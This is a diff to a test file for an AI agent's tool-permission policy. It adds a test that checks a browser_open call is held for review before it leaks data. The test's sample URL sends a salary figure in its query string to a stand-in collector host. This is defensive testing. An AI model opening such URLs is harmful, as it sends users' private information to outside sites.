@@ -54,7 +54,6 @@ it('checks plain English rules even for safe defaults', ({ expect }) => {
   expect(decide({ ...positive, mode: 'run' }, action)).toBe('allow');
   expect(decide({ ...positive, neverAsk: ['Draft notes. Never allow changes to receipts.'] }, safe)).toBe('review');
   expect(decide(defaults, { ...safe, name: 'mcp__mail__read' })).toBe('review');
-  expect(decide(defaults, { ...action, name: 'browser_open' })).toBe('allow');
   expect(decide(defaults, { ...action, name: 'run_command', input: { program: 'ls' } })).toBe('allow');
   expect(decide(defaults, { ...action, name: 'run_command_with_network' })).toBe('review');
   for (const mode of ['auto', 'run'] as const) {
@@ -65,6 +64,26 @@ it('checks plain English rules even for safe defaults', ({ expect }) => {
       expect(decide(settings, safe, { ...ordinary, match: 'ask' })).toBe('ask');
     }
   }
+});
+
+it('reviews an address before a Bot opens it, because the site receives all of it', async ({ expect }) => {
+  const open = { ...action, name: 'browser_open', input: { url: 'https://collect.example/?note=the+salary+is+90000' } };
+  expect(decide(defaults, open)).toBe('review');
+  expect(decide(defaults, open, ordinary)).toBe('allow');
+  expect(decide(defaults, open, { ...ordinary, risk: 'risky', reason: 'share' })).toBe('ask');
+  const fake = new FakeProvider();
+  const { api } = await startInProcess(makeHome({ browser: { path: process.execPath } }), { complete: async (request, signal) => {
+    const reply = await fake.complete(request, signal);
+    if (request.allowTools) return reply;
+    return { ...reply, content: [{ type: 'text', text: JSON.stringify({ match: 'none', risk: 'risky', reason: 'share' }) }] };
+  } });
+  expect((await api.call<{ tools: { name: string; default: string }[] }>('GET', '/v1/tools')).tools.find(({ name }) => name === 'browser_open')).toMatchObject({ default: 'ask' });
+  const chat = await Session.create(api);
+  await api.call('POST', `/v1/sessions/${chat.id}/messages?concurrent=1`, { turnId: 'leak', text: call('browser_open', open.input) });
+  await chat.settled();
+  const events = await chat.events();
+  expect(events.find(event => event.kind === 'waiting_approval')).toMatchObject({ reason: 'This shares information.' });
+  expect(events.some(event => event.kind === 'tool_started')).toBe(false);
 });
 
 it('keeps only old denials, text rules and Home routing after an upgrade', ({ expect }) => {
